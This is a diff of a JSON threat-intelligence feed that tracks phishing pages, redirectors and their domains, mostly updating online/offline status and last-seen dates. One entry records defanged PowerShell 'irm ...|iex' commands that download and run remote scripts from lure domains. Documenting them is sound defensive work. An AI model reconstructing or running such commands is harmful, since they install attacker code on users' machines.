      "host": "ultifunds.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-21"
     }
@@ -309688,11 +309499,11 @@
    ],
    "lure_from": [
     "tthcsslread21.cc",
+    "umttlsche01.cc",
+    "reptllsch01.cc",
     "checkogosdfg33.cc",
     "ttccssl20co.cc",
     "ttctsslre20.cc",
-    "umttlsche01.cc",
-    "reptllsch01.cc",
     "fudcomcheck.art"
    ]
   },
@@ -309978,11 +309789,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-02",
    "last_seen": "2026-11-03",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://vbsoaps.com/",
    "brand": null,
    "product": null,
@@ -310004,7 +309815,7 @@
    "hosts": [
     {
      "host": "vbsoaps.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-02",
      "last_seen": "2026-11-03"
     }
@@ -310533,11 +310344,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-25",
    "last_seen": "2026-12-08",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://www.vellomedia.com/",
    "brand": null,
    "product": null,
@@ -310559,7 +310370,7 @@
    "hosts": [
     {
      "host": "www.vellomedia.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-25",
      "last_seen": "2026-12-08"
     }
@@ -310698,11 +310509,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-12-06",
    "last_seen": "2026-12-08",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://veloperformance.cc/",
    "brand": null,
    "product": null,
@@ -310724,7 +310535,7 @@
    "hosts": [
     {
      "host": "veloperformance.cc",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-12-06",
      "last_seen": "2026-12-08"
     }
@@ -311156,11 +310967,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-11-02",
    "last_seen": "2026-11-03",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://vghmentalhealthservices.com/",
    "brand": null,
    "product": null,
@@ -311182,7 +310993,7 @@
    "hosts": [
     {
      "host": "vghmentalhealthservices.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-11-02",
      "last_seen": "2026-11-03"
     }
@@ -312199,11 +312010,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://villadreamcatcher-pelion.gr/el/",
    "brand": null,
    "product": null,
@@ -312225,7 +312036,7 @@
    "hosts": [
     {
      "host": "villadreamcatcher-pelion.gr",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -312452,11 +312263,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-12-05",
    "last_seen": "2026-12-08",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://www.vinacalcolombia.com/",
    "brand": null,
    "product": null,
@@ -312478,7 +312289,7 @@
    "hosts": [
     {
      "host": "www.vinacalcolombia.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-12-05",
      "last_seen": "2026-12-08"
     }
@@ -313920,7 +313731,7 @@
     },
     {
      "host": "dc-3766bb4e1616.vitolbusiness.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-12-08",
      "last_seen": "2026-12-08"
     },
@@ -313932,7 +313743,7 @@
     },
     {
      "host": "vitolbusiness.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-03",
      "last_seen": "2026-11-17"
     }
@@ -314838,8 +314649,8 @@
     "fudcomcheck.art",
     "ttccssl20co.cc",
     "ttctsslre20.cc",
-    "govrobczxc.cc",
-    "fcdnbovres.cc"
+    "umttlsche01.cc",
+    "reptllsch01.cc"
    ]
   },
   {
@@ -314990,7 +314801,7 @@
      "asn": "AS19437",
      "org": "SS-ASH - SECURED SERVERS LLC, US",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-12-07"
+     "last_seen": "2026-12-08"
     }
    ],
    "hosts": [
@@ -314998,7 +314809,7 @@
      "host": "vocacademyltd.com",
      "status": "online",
      "first_seen": "2026-10-26",
-     "last_seen": "2026-12-07"
+     "last_seen": "2026-12-08"
     }
    ],
    "actor": null,
@@ -322416,11 +322227,12 @@
    "actor_link": null,
    "commands": [
     "irm 'browse-gh-codes[.]beer/[id]'|iex",
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'browse-login[.]info/[id]'|iex"
+    "irm 'cloflare-codes[.]beer/[id]'|iex",
+    "irm 'codes-veri[.]beer/[id]'|iex"
    ],
    "connects_to": [
     "browse-gh-codes.beer",
+    "cloflare-codes.beer",
     "codes-veri.beer",
     "browse-login.info",
     "ncheck-brows.beer"
@@ -323415,11 +323227,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
-   "last_online": "2026-12-07",
-   "offline_since": "2026-12-07",
+   "last_online": "2026-12-08",
+   "offline_since": null,
    "url": "https://xn----7sbbdflfbby8aun3aqmu.xn--p1ai/",
    "brand": null,
    "product": null,
@@ -323448,7 +323260,7 @@
    "hosts": [
     {
      "host": "xn----7sbbdflfbby8aun3aqmu.xn--p1ai",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -325975,7 +325787,7 @@
      "asn": "AS396073",
      "org": "MAJESTIC-HOSTING-01 - Majestic Hosting Solutions, LLC, US",
      "first_seen": "2026-11-12",
-     "last_seen": "2026-12-07"
+     "last_seen": "2026-12-08"
     }
    ],
    "hosts": [
@@ -325983,7 +325795,7 @@
      "host": "www.xtracarehospital.com",
      "status": "online",
      "first_seen": "2026-11-12",
-     "last_seen": "2026-12-07"
+     "last_seen": "2026-12-08"
     }
    ],
    "actor": null,
@@ -327103,11 +326915,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-17",
    "last_seen": "2026-12-07",
    "last_online": "2026-12-08",
-   "offline_since": null,
+   "offline_since": "2026-12-08",
    "url": "https://yelphelper.com/",
    "brand": null,
    "product": null,
@@ -327129,7 +326941,7 @@
    "hosts": [
     {
      "host": "yelphelper.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-17",
      "last_seen": "2026-12-07"
     }
@@ -328997,9 +328809,10 @@
     "browse-gh-codes.beer",
     "browse-cloud.codes",
     "codes-veri.beer",
-    "ncheck-brows.beer",
     "codes.browse-cdn.beer",
-    "browse-login.info"
+    "browse-login.info",
+    "ncheck-brows.beer",
+    "cloflare-codes.beer"
    ]
   },
   {
@@ -329161,7 +328974,8 @@
     "browse-nnccodes.beer",
     "img-codes-cloude.info",
     "ncheck-brows.beer",
-    "browse-login.info"
+    "browse-login.info",
+    "cloflare-codes.beer"
    ]
   },
   {
@@ -332268,11 +332082,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-11-18",
    "last_seen": "2026-11-30",
    "last_online": "2026-12-08",
-   "offline_since": "2026-12-08",
+   "offline_since": null,
    "url": "https://zionwebmedia.com/",
    "brand": "Meta",
    "product": "Instagram",
@@ -332294,7 +332108,7 @@
    "hosts": [
     {
      "host": "zionwebmedia.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-11-18",
      "last_seen": "2026-11-30"
     }
